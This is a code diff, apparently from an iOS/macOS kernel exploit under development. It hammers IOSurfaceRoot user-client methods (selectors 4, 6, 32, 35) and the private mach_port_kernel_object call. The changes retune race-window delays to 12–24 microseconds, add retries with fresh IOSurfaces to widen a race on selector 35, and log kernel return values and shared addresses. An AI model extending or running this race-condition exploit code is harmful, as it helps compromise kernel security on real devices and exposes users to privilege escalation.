@@ -796,7 +796,7 @@
                         NSString *evFailDiag = @"none";
                         dispatch_queue_t evQ = dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0);
                         dispatch_group_t evGrp = dispatch_group_create();
-                        const int evDelays[6] = { 0, 1, 2, 3, 5, 10 };
+                        const int evDelays[6] = { 12, 14, 16, 18, 20, 24 };
                         typedef kern_return_t (*kp_mpko_r35_fn)(ipc_space_t, mach_port_name_t, unsigned int *, unsigned int *);
                         kp_mpko_r35_fn mpkoR35 = (kp_mpko_r35_fn)dlsym(RTLD_DEFAULT, "mach_port_kernel_object");
                         for (int ei = 0; ei < 24; ei++) {
@@ -835,6 +835,8 @@
                                         size_t sz4k = 0x1000;
                                         uint8_t *b4k = (uint8_t *)calloc(1, sz4k);
                                         kern_return_t kr4k = b4k ? io->callMethod(evConn, 4, &evLuIn, 1, NULL, 0, NULL, NULL, b4k, &sz4k) : (kern_return_t)0xe00002bd;
+                                        size_t szS6 = 0xc68;
+                                        kern_return_t krS6 = b4k ? io->callMethod(evConn, 6, &evLuIn, 1, NULL, 0, NULL, NULL, b4k, &szS6) : (kern_return_t)0xe00002bd;
                                         IOSurfaceRef lkS = IOSurfaceLookup(evRSid);
                                         size_t szLk = 0xc68;
                                         kern_return_t krLk = (b4k && lkS) ? io->callMethod(evConn, 4, &evLuIn, 1, NULL, 0, NULL, NULL, b4k, &szLk) : (kern_return_t)0xe00002bd;
@@ -855,9 +857,26 @@
                                         if (c2) io->serviceClose(c2);
                                         if (lkS) CFRelease(lkS);
                                         if (b4k) free(b4k);
-                                        evFailDiag = [NSString stringWithFormat:@"ei=%d,sid=%u,4k=0x%x(sz=%zu),lk=%d:0x%x,c2=0x%x,sr=0x%x,e40=0x%x(sz=%zu),mp=%u", ei, evRSid, kr4k, sz4k, lkS != NULL, krLk, krC2, krSr, krE40, szE40, fMpSid];
+                                        evFailDiag = [NSString stringWithFormat:@"ei=%d,sid=%u,4k=0x%x(sz=%zu),s6=0x%x(sz=%zu),lk=%d:0x%x,c2=0x%x,sr=0x%x,e40=0x%x(sz=%zu),mp=%u", ei, evRSid, kr4k, sz4k, krS6, szS6, lkS != NULL, krLk, krC2, krSr, krE40, szE40, fMpSid];
                                     }
                                     if (evLuFirstErr == KERN_SUCCESS) evLuFirstErr = elr;
+                                    // Retry with fresh surfaces so all 24 race slots exercise sel[35] across 12..24us
+                                    for (int rtry = 0; rtry < 4 && elr != KERN_SUCCESS; rtry++) {
+                                        IOSurfaceRef fbSurf = IOSurfaceCreate((__bridge CFDictionaryRef)((ei & 1) ? evRProps : props));
+                                        if (!fbSurf) break;
+                                        uint32_t fbSid = IOSurfaceGetID(fbSurf);
+                                        uint64_t fbIn = (uint64_t)fbSid;
+                                        size_t fbSz = 0xc68;
+                                        kern_return_t fbKr = io->callMethod(evConn, 4, &fbIn, 1, NULL, 0, NULL, NULL, evLuBuf, &fbSz);
+                                        if (fbKr == KERN_SUCCESS) {
+                                            CFRelease(evRSurf);
+                                            evRSurf = fbSurf;
+                                            evRSid = fbSid;
+                                            elr = fbKr;
+                                        } else {
+                                            CFRelease(fbSurf);
+                                        }
+                                    }
                                 }
                                 free(evLuBuf);
                             }
@@ -1018,6 +1037,8 @@
                     uint8_t *luOut32 = (uint8_t *)calloc(1, 0xc68);
                     size_t luSz32 = 0xc68;
                     kern_return_t kLu32 = luOut32 ? io->callMethod(srConn32, 4, &luIn32, 1, NULL, 0, NULL, NULL, luOut32, &luSz32) : (kern_return_t)0xe00002bd;
+                    size_t s6Sz32 = 0xc68;
+                    kern_return_t kS6_32 = (kLu32 != KERN_SUCCESS && luOut32) ? io->callMethod(srConn32, 6, &luIn32, 1, NULL, 0, NULL, NULL, luOut32, &s6Sz32) : kLu32;
                     uint64_t shVa32 = 0;
                     uint32_t shCnt32 = 1;
                     kern_return_t kSh32 = io->callMethod(srConn32, 32, NULL, 0, NULL, 0, &shVa32, &shCnt32, NULL, NULL);
@@ -1036,8 +1057,8 @@
                     }
                     io->callMethod(srConn32, 15, ucSc32, 2, NULL, 0, NULL, NULL, NULL, NULL);
                     if (surf32) IOSurfaceUnlock(surf32, 0, &lk32Seed);
-                    [report appendFormat:@"  IOSurfaceRoot sel[32] post-lu4(sid=%u): sh=0x%llx(0x%x) lu4=0x%x nz=%lu sidSlot=0x%llx\n",
-                     sid32, shVa32, kSh32, kLu32, (unsigned long)nzAfter, slotAfter];
+                    [report appendFormat:@"  IOSurfaceRoot sel[32] post-lu4(sid=%u): sh=0x%llx(0x%x) lu4=0x%x s6=0x%x nz=%lu sidSlot=0x%llx\n",
+                     sid32, shVa32, kSh32, kLu32, kS6_32, (unsigned long)nzAfter, slotAfter];
                     if (luOut32) free(luOut32);
                     io->serviceClose(srConn32);
                 }
